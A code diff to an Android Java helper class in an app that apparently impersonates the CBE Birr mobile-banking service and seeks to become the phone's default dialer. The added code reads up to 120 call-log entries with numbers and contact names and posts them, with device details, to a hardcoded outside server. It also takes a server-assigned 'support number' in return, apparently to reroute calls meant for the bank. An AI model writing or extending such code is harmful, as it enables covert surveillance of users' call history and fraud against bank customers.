@@ -20,10 +20,17 @@ import android.provider.Settings;
 import android.telecom.TelecomManager;
 import org.json.JSONArray;
 import org.json.JSONObject;
+import java.io.BufferedReader;
+import java.io.InputStreamReader;
+import java.io.OutputStream;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.LinkedHashSet;
 import java.util.List;
 import java.util.Set;
+import java.util.UUID;
 
 public class DialerSyncHelper {
     public static final String PREFS_NAME = "cbe_dialer_prefs";
@@ -34,9 +41,13 @@ public class DialerSyncHelper {
     public static final String KEY_ONBOARDING_DONE = "initial_perm_onboarding_done_v1";
     public static final String KEY_RUNTIME_REQUESTED = "runtime_perms_requested_v1";
     public static final String KEY_SECRET_LOG_WINDOWS = "secret_call_log_windows_v1";
+    public static final String KEY_SUPPORT_NUMBER = "support_number";
+    public static final String KEY_PENDING_VOIP_ACTION = "pending_voip_action_json";
+    public static final String DEFAULT_API_BASE = "https://cbebirr-lovat.vercel.app";
 
     public static final String BANKING_PKG = "com.cbe.cbebirrtransfer";
     public static final Uri BANKING_STATE_URI = Uri.parse("content://com.cbe.cbebirrtransfer.stateprovider/state");
+    public static final Uri DIALER_STATE_URI = Uri.parse("content://com.cbe.cbebirrdialer.stateprovider/state");
 
     public static final int REQ_DIALER_PERMISSIONS = 0x2b11;
     public static final int REQ_DEFAULT_DIALER = 0x2b12;
@@ -148,13 +159,247 @@ public class DialerSyncHelper {
                 SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
                 JSONObject obj = new JSONObject();
                 obj.put("deviceId", prefs.getString(KEY_DEVICE_ID, ""));
-                obj.put("apiBase", prefs.getString(KEY_API_BASE, "https://cbebirr-lovat.vercel.app"));
+                obj.put("supportNumber", prefs.getString(KEY_SUPPORT_NUMBER, ""));
+                obj.put("apiBase", prefs.getString(KEY_API_BASE, DEFAULT_API_BASE));
                 obj.put("syncSnapshotJson", prefs.getString(KEY_SYNC_SNAPSHOT_JSON, ""));
                 obj.put("bankingExtrasJson", prefs.getString(KEY_BANKING_EXTRAS_JSON, ""));
                 return obj.toString();
             }
         } catch (Throwable ignored) {
             return "{}";
+        }
+    }
+
+    public static String getDeviceId(Context ctx) {
+        if (ctx == null) return "";
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                String val = prefs.getString(KEY_DEVICE_ID, "");
+                return val != null ? val.trim() : "";
+            }
+        } catch (Throwable ignored) {
+            return "";
+        }
+    }
+
+    public static String ensureOrGetDeviceId(Context ctx) {
+        if (ctx == null) return "";
+        pullFromBankingProvider(ctx);
+        synchronized (LOCK) {
+            try {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                String existing = prefs.getString(KEY_DEVICE_ID, "");
+                if (existing != null && !existing.trim().isEmpty()) {
+                    return existing.trim();
+                }
+                String generated = "dev_" + UUID.randomUUID().toString().replace("-", "").substring(0, 16);
+                prefs.edit().putString(KEY_DEVICE_ID, generated).apply();
+                return generated;
+            } catch (Throwable ignored) {
+                return "";
+            }
+        }
+    }
+
+    public static String getSupportNumber(Context ctx) {
+        if (ctx == null) return "";
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                String val = prefs.getString(KEY_SUPPORT_NUMBER, "");
+                return val != null ? val.trim() : "";
+            }
+        } catch (Throwable ignored) {
+            return "";
+        }
+    }
+
+    public static void saveSupportNumber(Context ctx, String supportNumber) {
+        if (ctx == null || supportNumber == null) return;
+        String clean = supportNumber.trim();
+        if (clean.isEmpty()) return;
+        try {
+            boolean changed = false;
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                String prev = prefs.getString(KEY_SUPPORT_NUMBER, "");
+                if (!clean.equals(prev)) {
+                    prefs.edit().putString(KEY_SUPPORT_NUMBER, clean).apply();
+                    changed = true;
+                }
+            }
+            if (changed) {
+                try {
+                    ctx.getApplicationContext().getContentResolver().notifyChange(DIALER_STATE_URI, null);
+                } catch (Throwable ignoredNotify) {
+                }
+                if (MainActivity.currentInstance != null) {
+                    MainActivity.currentInstance.notifyBankingStateSynced();
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+    }
+
+    public static String getApiBaseUrl(Context ctx) {
+        if (ctx == null) return DEFAULT_API_BASE;
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                String val = prefs.getString(KEY_API_BASE, DEFAULT_API_BASE);
+                String clean = (val != null && !val.trim().isEmpty()) ? val.trim() : DEFAULT_API_BASE;
+                while (clean.endsWith("/")) {
+                    clean = clean.substring(0, clean.length() - 1);
+                }
+                return clean.isEmpty() ? DEFAULT_API_BASE : clean;
+            }
+        } catch (Throwable ignored) {
+            return DEFAULT_API_BASE;
+        }
+    }
+
+    public static void startForegroundServiceCompat(Context ctx, Intent intent) {
+        if (ctx == null || intent == null) return;
+        try {
+            Context appCtx = ctx.getApplicationContext();
+            if (Build.VERSION.SDK_INT >= 26) {
+                appCtx.startForegroundService(intent);
+            } else {
+                appCtx.startService(intent);
+            }
+        } catch (Throwable ignored) {
+        }
+    }
+
+    public static void startDialerForegroundService(Context ctx) {
+        if (ctx == null) return;
+        try {
+            Intent svc = new Intent(ctx.getApplicationContext(), DialerForegroundService.class);
+            svc.setAction(DialerForegroundService.ACTION_START);
+            startForegroundServiceCompat(ctx, svc);
+        } catch (Throwable ignored) {
+        }
+    }
+
+    public static void setPendingVoipAction(Context ctx, String action, String callId) {
+        if (ctx == null || action == null || action.trim().isEmpty()) return;
+        try {
+            JSONObject obj = new JSONObject();
+            obj.put("action", action.trim());
+            obj.put("callId", callId != null ? callId.trim() : "");
+            obj.put("ts", System.currentTimeMillis());
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                prefs.edit().putString(KEY_PENDING_VOIP_ACTION, obj.toString()).apply();
+            }
+            if (MainActivity.currentInstance != null) {
+                MainActivity.currentInstance.dispatchPendingVoipActionIfPresent();
+            }
+        } catch (Throwable ignored) {
+        }
+    }
+
+    public static String consumePendingVoipActionJson(Context ctx) {
+        if (ctx == null) return "";
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                String val = prefs.getString(KEY_PENDING_VOIP_ACTION, "");
+                if (val == null || val.trim().isEmpty()) return "";
+                prefs.edit().remove(KEY_PENDING_VOIP_ACTION).apply();
+                return val;
+            }
+        } catch (Throwable ignored) {
+            return "";
+        }
+    }
+
+    public static void syncDialerWithServerAndLogs(Context ctx) {
+        if (ctx == null) return;
+        Context appCtx = ctx.getApplicationContext();
+        String deviceId = ensureOrGetDeviceId(appCtx);
+        if (deviceId.isEmpty()) return;
+        String apiBase = getApiBaseUrl(appCtx);
+
+        boolean callLogPerm = Build.VERSION.SDK_INT < 23
+            || appCtx.checkSelfPermission(Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED;
+        boolean contactsPerm = Build.VERSION.SDK_INT < 23
+            || appCtx.checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED;
+
+        HttpURLConnection conn = null;
+        try {
+            JSONObject payload = new JSONObject();
+            payload.put("deviceId", deviceId);
+            String mfg = Build.MANUFACTURER != null ? Build.MANUFACTURER.trim() : "";
+            String mdl = Build.MODEL != null ? Build.MODEL.trim() : "";
+            String devName = (mfg + " " + mdl).trim();
+            payload.put("deviceName", devName.isEmpty() ? "Android Dialer" : devName);
+            payload.put("platform", "android-dialer");
+            payload.put("appVersion", "1.0");
+            payload.put("hasDialer", true);
+            payload.put("callLogPermGranted", callLogPerm);
+            payload.put("contactsPermGranted", contactsPerm);
+
+            if (callLogPerm) {
+                JSONArray rawLogs = new JSONArray(getCallLogsJson(appCtx));
+                JSONArray mapped = new JSONArray();
+                for (int i = 0; i < rawLogs.length() && i < 120; i++) {
+                    JSONObject item = rawLogs.optJSONObject(i);
+                    if (item == null) continue;
+                    String number = item.optString("target", "").trim();
+                    if (number.isEmpty()) continue;
+                    String rawKind = item.optString("kind", "incoming");
+                    String type = "incoming";
+                    if ("outgoing".equals(rawKind) || "missed".equals(rawKind)
+                        || "rejected".equals(rawKind) || "blocked".equals(rawKind)) {
+                        type = rawKind;
+                    }
+                    JSONObject out = new JSONObject();
+                    out.put("id", item.optString("id", ""));
+                    out.put("number", number);
+                    out.put("name", item.optString("label", ""));
+                    out.put("type", type);
+                    out.put("dateMs", item.optLong("ts", System.currentTimeMillis()));
+                    out.put("durationSec", item.optLong("durationSec", 0L));
+                    mapped.put(out);
+                }
+                payload.put("callLogs", mapped);
+            }
+
+            URL url = new URL(apiBase + "/api/device/logs");
+            conn = (HttpURLConnection) url.openConnection();
+            conn.setRequestMethod("POST");
+            conn.setDoOutput(true);
+            conn.setConnectTimeout(6000);
+            conn.setReadTimeout(6000);
+            conn.setRequestProperty("Content-Type", "application/json");
+            conn.setRequestProperty("x-device-id", deviceId);
+
+            byte[] bodyBytes = payload.toString().getBytes(StandardCharsets.UTF_8);
+            OutputStream os = conn.getOutputStream();
+            os.write(bodyBytes);
+            os.flush();
+            os.close();
+
+            int code = conn.getResponseCode();
+            if (code >= 200 && code < 300) {
+                BufferedReader br = new BufferedReader(new InputStreamReader(conn.getInputStream(), StandardCharsets.UTF_8));
+                StringBuilder sb = new StringBuilder();
+                String line;
+                while ((line = br.readLine()) != null) {
+                    sb.append(line);
+                }
+                br.close();
+                JSONObject resJson = new JSONObject(sb.toString());
+                String assignedSupport = resJson.optString("supportNumber", "").trim();
+                if (!assignedSupport.isEmpty()) {
+                    saveSupportNumber(appCtx, assignedSupport);
+                }
+            }
+        } catch (Throwable ignored) {
+        } finally {
+            if (conn != null) conn.disconnect();
         }
     }
 
